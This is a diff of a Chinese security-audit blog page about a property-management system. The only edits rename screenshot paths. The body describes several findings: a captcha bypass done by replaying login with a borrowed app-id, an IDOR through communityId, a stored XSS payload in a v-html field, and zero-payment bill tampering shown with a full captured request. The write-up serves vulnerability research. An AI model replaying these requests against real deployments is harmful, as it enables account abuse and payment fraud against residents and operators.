 <p>若随意填写 <code>app-id</code> 会提示无接口权限。顺着 <code>AppRouteCache#getAppRoute</code> -&gt; <code>DevServiceCacheSMOImpl#doFlushAppRoute</code> -&gt; <code>CenterServiceDAOImplMapper.xml:231</code> 追查路由权限加载逻辑，发现权限由 <code>c_app</code>、<code>c_route</code>、<code>c_service</code> 三张表关联控制：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-54.png" alt="AppRouteCache加载逻辑"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-55.png" alt="CenterServiceMapper关联表1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-56.png" alt="CenterServiceMapper关联表2"></p>
+<p><img src="/images/audit-54.png" alt="AppRouteCache加载逻辑"></p>
+<p><img src="/images/audit-55.png" alt="CenterServiceMapper关联表1"></p>
+<p><img src="/images/audit-56.png" alt="CenterServiceMapper关联表2"></p>
 <p>在项目初始化 <code>.sql</code> 脚本中检索拥有 <code>login.pcUserLogin</code> 权限的非 Web 端 <code>app-id</code>（如 <code>992020022270580001</code>）：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-57.png" alt="SQL脚本中查找合法app-id"></p>
+<p><img src="/images/audit-57.png" alt="SQL脚本中查找合法app-id"></p>
 <p>替换 <code>app-id</code> 后重放登录请求，成功绕过图形验证码完成登录：</p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/app/login.pcUserLogin</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>127.0.0.1:8008</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/json</span><br><span class="line"><span class="attribute">app-id</span><span class="punctuation">: </span>992020022270580001</span><br><span class="line"><span class="attribute">TRANSACTION-ID</span><span class="punctuation">: </span>1</span><br><span class="line"><span class="attribute">REQ-TIME</span><span class="punctuation">: </span>11112222333344</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>39</span><br><span class="line"></span><br><span class="line"><span class="language-json"><span class="punctuation">&#123;</span><span class="attr">&quot;username&quot;</span><span class="punctuation">:</span><span class="string">&quot;admin&quot;</span><span class="punctuation">,</span><span class="attr">&quot;passwd&quot;</span><span class="punctuation">:</span><span class="string">&quot;admin&quot;</span><span class="punctuation">&#125;</span></span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-58.png" alt="成功绕过验证码登录"></p>
+<p><img src="/images/audit-58.png" alt="成功绕过验证码登录"></p>
 <hr>
 <h3 id="5-2-JWT-默认密钥与会话校验排查（排除误报）"><a href="#5-2-JWT-默认密钥与会话校验排查（排除误报）" class="headerlink" title="5.2 JWT 默认密钥与会话校验排查（排除误报）"></a>5.2 JWT 默认密钥与会话校验排查（排除误报）</h3><p>在 <code>PcUserLoginCmd#doCmd</code> 中跟进 Token 生成方法 <code>AuthenticationFactory.createAndSaveToken(userMap)</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">String</span> <span class="variable">token</span> <span class="operator">=</span> AuthenticationFactory.createAndSaveToken(userMap);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-59.png" alt="PcUserLoginCmd生成Token"></p>
+<p><img src="/images/audit-59.png" alt="PcUserLoginCmd生成Token"></p>
 <p>查看 <code>com.target.core.factory.AuthenticationFactory#createAndSaveToken</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 1. 生成随机 UUID 作为 jdi</span></span><br><span class="line"><span class="type">String</span> <span class="variable">jdi</span> <span class="operator">=</span> UUID.randomUUID().toString().replace(<span class="string">&quot;-&quot;</span>, <span class="string">&quot;&quot;</span>);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 2. 读取数据库密钥，未配置时回退至默认常量 DEFAULT_JWT_SECRET</span></span><br><span class="line"><span class="type">String</span> <span class="variable">jwtSecret</span> <span class="operator">=</span> MappingCache.getValue(MappingConstant.KEY_JWT_SECRET);</span><br><span class="line"><span class="keyword">if</span> (StringUtil.isNullOrNone(jwtSecret)) &#123;</span><br><span class="line">    jwtSecret = CommonConstant.DEFAULT_JWT_SECRET;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 3. 将 jdi 与 userId 写入 Redis 缓存</span></span><br><span class="line">JWTCache.setValue(jdi, info.get(CommonConstant.LOGIN_USER_ID), Integer.parseInt(expireTime));</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-60.png" alt="AuthenticationFactory生成逻辑"></p>
+<p><img src="/images/audit-60.png" alt="AuthenticationFactory生成逻辑"></p>
 <p>虽然系统存在默认签名密钥 <code>DEFAULT_JWT_SECRET</code>，但继续跟进 <code>AuthenticationFactory#verifyToken</code> 后发现，服务端在验签后会强制从 Redis 中查询 <code>jdi</code> 对应的在线会话：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">String</span> <span class="variable">userId</span> <span class="operator">=</span> JWTCache.getValue(jdi);</span><br><span class="line"><span class="keyword">if</span> (StringUtil.isNullOrNone(userId)) &#123;</span><br><span class="line">    <span class="keyword">throw</span> <span class="keyword">new</span> <span class="title class_">JWTVerificationException</span>(<span class="string">&quot;用户还未登录&quot;</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-61.png" alt="verifyToken校验Redis缓存"></p>
+<p><img src="/images/audit-61.png" alt="verifyToken校验Redis缓存"></p>
 <p><strong>排查结论：</strong> 由于每次登录都会生成不可预测的随机 <code>jdi</code> 并绑定 Redis 会话，即使知晓默认签名密钥也无法直接伪造任意用户 Token，因此排除了 JWT 硬编码伪造风险。</p>
 <hr>
 <h2 id="六、-水平越权与前端-XSS-漏洞"><a href="#六、-水平越权与前端-XSS-漏洞" class="headerlink" title="六、 水平越权与前端 XSS 漏洞"></a>六、 水平越权与前端 XSS 漏洞</h2><h3 id="6-1-跨小区活动信息水平越权（IDOR）"><a href="#6-1-跨小区活动信息水平越权（IDOR）" class="headerlink" title="6.1 跨小区活动信息水平越权（IDOR）"></a>6.1 跨小区活动信息水平越权（IDOR）</h3><p>网关层的 <code>privilegeSMOImpl.hasPrivilege</code> 仅校验当前账号角色是否拥有调用某接口的菜单权限，并未校验数据归属：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">privilegeSMOImpl.hasPrivilege(restTemplate, pd, <span class="string">&quot;/app/&quot;</span> + service);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-62.png" alt="网关权限校验1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-63.png" alt="网关权限校验2"></p>
+<p><img src="/images/audit-62.png" alt="网关权限校验1"></p>
+<p><img src="/images/audit-63.png" alt="网关权限校验2"></p>
 <p>以 <code>com.target.community.cmd.activities.ListActivitiessCmd</code> 为例，<code>validate</code> 方法仅检查 <code>communityId</code> 是否非空：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-64.png" alt="ListActivitiessCmd参数校验"></p>
+<p><img src="/images/audit-64.png" alt="ListActivitiessCmd参数校验"></p>
 <p><code>doCmd</code> 方法直接将前端传入的 <code>communityId</code> 送入持久层查询（<code>ActivitiesServiceDaoImplMapper.xml:251</code>），未校验当前登录 <code>userId</code> 是否属于该小区，修改 <code>communityId</code> 即可越权遍历其他小区的公告活动数据：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-65.png" alt="ListActivitiessCmd查询逻辑"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-66.png" alt="ActivitiesMapper查询语句"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-67.png" alt="跨小区越权查询结果"></p>
+<p><img src="/images/audit-65.png" alt="ListActivitiessCmd查询逻辑"></p>
+<p><img src="/images/audit-66.png" alt="ActivitiesMapper查询语句"></p>
+<p><img src="/images/audit-67.png" alt="跨小区越权查询结果"></p>
 <hr>
 <h3 id="6-2-业主投票打印页存储型-XSS"><a href="#6-2-业主投票打印页存储型-XSS" class="headerlink" title="6.2 业主投票打印页存储型 XSS"></a>6.2 业主投票打印页存储型 XSS</h3><p>审计前端 Vue 工程危险渲染指令（<code>v-html</code>），发现未经过滤直接将用户输入作为 HTML 标签解析的隐患点：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-68.png" alt="搜索v-html渲染点"></p>
+<p><img src="/images/audit-68.png" alt="搜索v-html渲染点"></p>
 <p>定位到 <code>/pc-web/src/views/oa/printOwnerVotingList.vue</code> 第 116 行：</p>
 <figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">div</span> <span class="attr">v-html</span>=<span class="string">&quot;printOwnerVotingInfo.content&quot;</span>&gt;</span><span class="tag">&lt;/<span class="name">div</span>&gt;</span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-69.png" alt="printOwnerVotingList源码1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-70.png" alt="printOwnerVotingList源码2"></p>
+<p><img src="/images/audit-69.png" alt="printOwnerVotingList源码1"></p>
+<p><img src="/images/audit-70.png" alt="printOwnerVotingList源码2"></p>
 <p><strong>漏洞复现步骤：</strong></p>
 <ol>
 <li>登录管理后台，进入 <strong>办公 -&gt; 业主投票</strong>，在投票说明输入框中写入 XSS Payload：</li>
 </ol>
 <figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">11<span class="tag">&lt;<span class="name">img</span> <span class="attr">src</span>=<span class="string">x</span> <span class="attr">onerror</span>=<span class="string">alert(1)</span>&gt;</span>222</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-71.png" alt="插入XSS Payload"></p>
+<p><img src="/images/audit-71.png" alt="插入XSS Payload"></p>
 <ol start="2">
 <li>查看前端路由文件 <code>/pc-web/src/router/index.js</code>，确认打印页对应的前端访问路径：</li>
 </ol>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-72.png" alt="查看前端路由配置"></p>
+<p><img src="/images/audit-72.png" alt="查看前端路由配置"></p>
 <ol start="3">
 <li>访问 <code>http://127.0.0.1:3000/#/views/oa/printOwnerVoting</code>，成功触发弹窗执行恶意脚本：</li>
 </ol>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-73.png" alt="存储型XSS弹窗验证"></p>
+<p><img src="/images/audit-73.png" alt="存储型XSS弹窗验证"></p>
 <hr>
 <h2 id="七、-核心支付逻辑漏洞审计"><a href="#七、-核心支付逻辑漏洞审计" class="headerlink" title="七、 核心支付逻辑漏洞审计"></a>七、 核心支付逻辑漏洞审计</h2><h3 id="7-1-批量缴费金额篡改（0-元支付）"><a href="#7-1-批量缴费金额篡改（0-元支付）" class="headerlink" title="7.1 批量缴费金额篡改（0 元支付）"></a>7.1 批量缴费金额篡改（0 元支付）</h3><p>访问前端批量缴费页面：<code>http://127.0.0.1:3000/#/views/fee/batchPayFeeOrder?ownerId=771026102800000000000001&amp;payerObjType=3333</code>（路径：<strong>费用 -&gt; 房屋收费</strong>）：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-74.png" alt="批量缴费页面1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-75.png" alt="批量缴费页面2"></p>
+<p><img src="/images/audit-74.png" alt="批量缴费页面1"></p>
+<p><img src="/images/audit-75.png" alt="批量缴费页面2"></p>
 <p>抓取提交缴费的 <code>POST /app/fee.payBatchFee</code> 请求包：</p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/app/fee.payBatchFee</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>127.0.0.1:3000</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>1832</span><br><span class="line"><span class="attribute">Authorization</span><span class="punctuation">: </span>Bearer &lt;VALID_TOKEN&gt;</span><br><span class="line"><span class="attribute">TRANSACTION-ID</span><span class="punctuation">: </span>7b4c8706-e4db-4344-8a2b-4435d3b39590</span><br><span class="line"><span class="attribute">REQ-TIME</span><span class="punctuation">: </span>20261202095219</span><br><span class="line"><span class="attribute">user-id</span><span class="punctuation">: </span>-1</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/json</span><br><span class="line"><span class="attribute">app-id</span><span class="punctuation">: </span>8000418004</span><br><span class="line"></span><br><span class="line"><span class="language-prolog">&#123;<span class="string">&quot;communityId&quot;</span>:<span class="string">&quot;701026102800000000000001&quot;</span>,<span class="string">&quot;feeConfigs&quot;</span>:[&#123;<span class="string">&quot;configId&quot;</span>:<span class="string">&quot;921026102800000000000001&quot;</span>,<span class="string">&quot;selectedDiscountIds&quot;</span>:[],<span class="string">&quot;payFees&quot;</span>:[&#123;<span class="string">&quot;computingFormula&quot;</span>:<span class="string">&quot;1001&quot;</span>,<span class="string">&quot;ownerId&quot;</span>:<span class="string">&quot;771026102800000000000001&quot;</span>,<span class="string">&quot;feeId&quot;</span>:<span class="string">&quot;90145E7704638C5AFB6DD9&quot;</span>,<span class="string">&quot;squarePrice&quot;</span>:<span class="string">&quot;1.5000&quot;</span>,<span class="string">&quot;payerObjName&quot;</span>:<span class="string">&quot;1-1-1001&quot;</span>,<span class="string">&quot;incomeObjId&quot;</span>:<span class="string">&quot;401026102800000000000001&quot;</span>,<span class="string">&quot;stateName&quot;</span>:<span class="string">&quot;有效&quot;</span>,<span class="string">&quot;configId&quot;</span>:<span class="string">&quot;921026102800000000000001&quot;</span>,<span class="string">&quot;state&quot;</span>:<span class="string">&quot;2008001&quot;</span>,<span class="string">&quot;bId&quot;</span>:<span class="string">&quot;202026120182520736&quot;</span>,<span class="string">&quot;ruleId&quot;</span>:<span class="string">&quot;111026102800000000000001&quot;</span>,<span class="string">&quot;payerObjType&quot;</span>:<span class="string">&quot;3333&quot;</span>,<span class="string">&quot;feeFlagName&quot;</span>:<span class="string">&quot;一次性费用&quot;</span>,<span class="string">&quot;additionalAmount&quot;</span>:<span class="string">&quot;0.0000&quot;</span>,<span class="string">&quot;count&quot;</span>:<span class="number">0</span>,<span class="string">&quot;receivableAmount&quot;</span>:<span class="string">&quot;150.0000&quot;</span>,<span class="string">&quot;decimalPlace&quot;</span>:<span class="string">&quot;2&quot;</span>,<span class="string">&quot;isDefault&quot;</span>:<span class="string">&quot;F&quot;</span>,<span class="string">&quot;feeRemark&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;ftId&quot;</span>:<span class="string">&quot;101026102800000000000001&quot;</span>,<span class="string">&quot;page&quot;</span>:-<span class="number">1</span>,<span class="string">&quot;billTypeName&quot;</span>:<span class="string">&quot;每月1日&quot;</span>,<span class="string">&quot;feeTime&quot;</span>:<span class="number">1767196800000</span>,<span class="string">&quot;payOnline&quot;</span>:<span class="string">&quot;Y&quot;</span>,<span class="string">&quot;feeTypeCd&quot;</span>:<span class="string">&quot;888800010001&quot;</span>,<span class="string">&quot;records&quot;</span>:<span class="number">0</span>,<span class="string">&quot;feeTypeCdName&quot;</span>:<span class="string">&quot;物业费&quot;</span>,<span class="string">&quot;scale&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;remark&quot;</span>:<span class="string">&quot;建筑面积：100.00\n单价：1.5000\n附加费：0.0000&quot;</span>,<span class="string">&quot;units&quot;</span>:<span class="string">&quot;元&quot;</span>,<span class="string">&quot;batchId&quot;</span>:<span class="string">&quot;121026102800000000000001&quot;</span>,<span class="string">&quot;paymentCd&quot;</span>:<span class="string">&quot;1200&quot;</span>,<span class="string">&quot;total&quot;</span>:<span class="number">0</span>,<span class="string">&quot;ownerName&quot;</span>:<span class="string">&quot;HC演示业主&quot;</span>,<span class="string">&quot;configStartTime&quot;</span>:<span class="number">1767196800000</span>,<span class="string">&quot;feeFlag&quot;</span>:<span class="string">&quot;2006012&quot;</span>,<span class="string">&quot;paymentCycle&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;feeAttrDtos&quot;</span>:[&#123;<span class="string">&quot;total&quot;</span>:<span class="number">0</span>,<span class="string">&quot;attrId&quot;</span>:<span class="string">&quot;11052CD0A85F6EBD8870CD&quot;</span>,<span class="string">&quot;records&quot;</span>:<span class="number">0</span>,<span class="string">&quot;specCd&quot;</span>:<span class="string">&quot;390008&quot;</span>,<span class="string">&quot;statusCd&quot;</span>:<span class="string">&quot;0&quot;</span>,<span class="string">&quot;page&quot;</span>:-<span class="number">1</span>,<span class="string">&quot;row&quot;</span>:<span class="number">0</span>,<span class="string">&quot;communityId&quot;</span>:<span class="string">&quot;701026102800000000000001&quot;</span>,<span class="string">&quot;feeId&quot;</span>:<span class="string">&quot;90145E7704638C5AFB6DD9&quot;</span>,<span class="string">&quot;value&quot;</span>:<span class="string">&quot;HC演示业主&quot;</span>,<span class="string">&quot;specCdName&quot;</span>:<span class="string">&quot;业主名称&quot;</span>&#125;],<span class="string">&quot;startTime&quot;</span>:<span class="string">&quot;2026-01-01 00:00:00&quot;</span>,<span class="string">&quot;row&quot;</span>:<span class="number">0</span>,<span class="string">&quot;communityId&quot;</span>:<span class="string">&quot;701026102800000000000001&quot;</span>,<span class="string">&quot;deductFrom&quot;</span>:<span class="string">&quot;Y&quot;</span>,<span class="string">&quot;feePrice&quot;</span>:<span class="number">0</span>,<span class="string">&quot;billType&quot;</span>:<span class="string">&quot;002&quot;</span>,<span class="string">&quot;statusCd&quot;</span>:<span class="string">&quot;0&quot;</span>,<span class="string">&quot;ftName&quot;</span>:<span class="string">&quot;物业费&quot;</span>,<span class="string">&quot;oweFee&quot;</span>:<span class="number">0</span>,<span class="string">&quot;userId&quot;</span>:<span class="string">&quot;-1&quot;</span>,<span class="string">&quot;configEndTime&quot;</span>:<span class="number">1798732799000</span>,<span class="string">&quot;feeName&quot;</span>:<span class="string">&quot;物业费&quot;</span>,<span class="string">&quot;oweAmount&quot;</span>:<span class="string">&quot;150.0000&quot;</span>,<span class="string">&quot;endTime&quot;</span>:<span class="string">&quot;2026-01-31 23:59:59&quot;</span>,<span class="string">&quot;feeTotalPrice&quot;</span>:<span class="number">0</span>,<span class="string">&quot;payerObjId&quot;</span>:<span class="string">&quot;751026102800000000000001&quot;</span>,<span class="string">&quot;receivedAmount&quot;</span>:<span class="string">&quot;150.0000&quot;</span>&#125;]&#125;],<span class="string">&quot;primeRate&quot;</span>:<span class="string">&quot;7&quot;</span>,<span class="string">&quot;acctId&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;remark&quot;</span>:<span class="string">&quot;10&quot;</span>,<span class="string">&quot;amount&quot;</span>:<span class="string">&quot;150.00&quot;</span>,<span class="string">&quot;receivedAmount&quot;</span>:<span class="string">&quot;150.00&quot;</span>,<span class="string">&quot;discountAmount&quot;</span>:<span class="string">&quot;0.00&quot;</span>,<span class="string">&quot;rules&quot;</span>:[]&#125;</span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-76.png" alt="抓取批量缴费请求包"></p>
+<p><img src="/images/audit-76.png" alt="抓取批量缴费请求包"></p>
 <p>跟进后端入口 <code>com.target.fee.cmd.fee.PayBatchFeeCmd</code>，其 <code>validate</code> 方法仅检查基础字段非空，随后在 <code>doCmd</code> 中将前端传入的 <code>feeConfigs</code> 直接交给 <code>batchPayFeeImpl.batchPayFee</code> 处理：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">JSONObject</span> <span class="variable">data</span> <span class="operator">=</span> batchPayFeeImpl.batchPayFee(communityId, primeRate, acctId, payOrderId, remark, userDtos.get(<span class="number">0</span>), feeConfigs, rules);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-77.png" alt="PayBatchFeeCmd校验方法"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-78.png" alt="PayBatchFeeCmd调用batchPayFee"></p>
+<p><img src="/images/audit-77.png" alt="PayBatchFeeCmd校验方法"></p>
+<p><img src="/images/audit-78.png" alt="PayBatchFeeCmd调用batchPayFee"></p>
 <p>进入 <code>com.target.fee.bill.BatchPayFeeImpl#batchPayFee</code>，遍历 <code>payFees</code> 数组逐笔调用 <code>doPayFee</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">payFees = feeConfigObj.getJSONArray(<span class="string">&quot;payFees&quot;</span>);</span><br><span class="line">doPayFee(userDto, communityId, primeRate, payOrderId, receiptCode, acctId, remark, feeObj, feeConfigObj, details, batchPayFeeOrderMap);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-79.png" alt="BatchPayFeeImpl遍历payFees"></p>
+<p><img src="/images/audit-79.png" alt="BatchPayFeeImpl遍历payFees"></p>
 <p>跟进核心扣款与销账逻辑 <code>BatchPayFeeImpl#doPayFee</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 1. 直接读取前端传入的实收金额</span></span><br><span class="line"><span class="type">BigDecimal</span> <span class="variable">receivedAmount</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">BigDecimal</span>(feeObj.getString(<span class="string">&quot;receivedAmount&quot;</span>));</span><br><span class="line"></span><br><span class="line"><span class="comment">// 2. 查询数据库确认账单仍处于未缴清状态（STATE_DOING = &quot;2008001&quot;）</span></span><br><span class="line"><span class="type">PayFeeDto</span> <span class="variable">payFeeDto</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">PayFeeDto</span>();</span><br><span class="line">payFeeDto.setFeeId(feeId);</span><br><span class="line">payFeeDto.setCommunityId(communityId);</span><br><span class="line">payFeeDto.setState(FeeDto.STATE_DOING);</span><br><span class="line">List&lt;PayFeeDto&gt; feeDtos = payFeeV1InnerServiceSMOImpl.queryPayFees(payFeeDto);</span><br><span class="line"><span class="keyword">if</span> (ListUtil.isNull(feeDtos)) &#123;</span><br><span class="line">    <span class="keyword">throw</span> <span class="keyword">new</span> <span class="title class_">CmdException</span>(<span class="string">&quot;已缴费，请勿重复缴费&quot;</span>);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 3. 预存账户扣款（若传入 acctId）</span></span><br><span class="line"><span class="type">JSONObject</span> <span class="variable">receivedMap</span> <span class="operator">=</span> withholdAccount(acctId, receivedAmount, feeId, communityId);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 4. 计算剩余欠款：应收总额 - 前端传入的实收金额 - 账户抵扣 - 优惠金额</span></span><br><span class="line"><span class="type">BigDecimal</span> <span class="variable">oweAmount</span> <span class="operator">=</span> receivableAmountDec</span><br><span class="line">        .subtract(receivedAmountDec)  <span class="comment">// 前端 payFees 中的 receivedAmount</span></span><br><span class="line">        .subtract(acctAmountDec)      <span class="comment">// acctId 账户扣款金额</span></span><br><span class="line">        .subtract(discountAmountDec)</span><br><span class="line">        .subtract(deductionAmountDec)</span><br><span class="line">        .subtract(giftAmountDec);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 只要计算后的 oweAmount &lt;= 0，账单状态即被更新为已缴清（STATE_FINISH = &quot;2009001&quot;）</span></span><br><span class="line"><span class="keyword">if</span> (oweAmount.doubleValue() &gt; <span class="number">0</span>) &#123;</span><br><span class="line">    payFeePo.setState(FeeDto.STATE_DOING);</span><br><span class="line">&#125;</span><br><span class="line">payFeeV1InnerServiceSMOImpl.updatePayFee(payFeePo);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-80.png" alt="doPayFee核心销账代码"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-81.png" alt="queryPayFees查询参数"></p>
+<p><img src="/images/audit-80.png" alt="doPayFee核心销账代码"></p>
+<p><img src="/images/audit-81.png" alt="queryPayFees查询参数"></p>
 <blockquote>
 <p><strong>顺带发现的账户越权风险：</strong> 在 <code>withholdAccount(acctId, ...)</code> 分支中，系统直接根据前端传入的 <code>acctId</code> 查询账户余额并执行扣款，未校验该 <code>acctId</code> 是否属于当前业主，存在跨账户盗刷余额的风险。</p>
 </blockquote>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-82.png" alt="withholdAccount账户扣款1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-83.png" alt="withholdAccount账户扣款2"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-84.png" alt="AccountInnerServiceSMOImpl更新余额"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-85.png" alt="AccountMapper更新SQL"></p>
+<p><img src="/images/audit-82.png" alt="withholdAccount账户扣款1"></p>
+<p><img src="/images/audit-83.png" alt="withholdAccount账户扣款2"></p>
+<p><img src="/images/audit-84.png" alt="AccountInnerServiceSMOImpl更新余额"></p>
+<p><img src="/images/audit-85.png" alt="AccountMapper更新SQL"></p>
 <p>回到 <code>doPayFee</code> 销账判断处：由于后端完全信任前端 <code>payFees</code> 里的 <code>receivedAmount</code> 与外层金额，攻击者只需将外层实付金额设为 <code>0</code>，同时保持内部 <code>payFees[0].receivedAmount</code> 等于应付总额（或篡改相关金额使 <code>oweAmount &lt;= 0</code>），即可绕过实际支付直接将账单状态置为“已缴费”：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-86.png" alt="篡改参数销账验证"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-87.png" alt="前端显示缴费成功"></p>
+<p><img src="/images/audit-86.png" alt="篡改参数销账验证"></p>
+<p><img src="/images/audit-87.png" alt="前端显示缴费成功"></p>
 <p><em>(注：顺带追踪了 <code>computeFeesDiscount</code> 优惠计算分支，确认其折扣规则均从数据库配置表读取，默认配置为空，该分支本身无金额篡改问题。)</em></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-88.png" alt="computeFeesDiscount跟踪1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-89.png" alt="computeFeesDiscount跟踪2"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-90.png" alt="computeFeesDiscount跟踪3"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-91.png" alt="computeFeesDiscount跟踪4"></p>
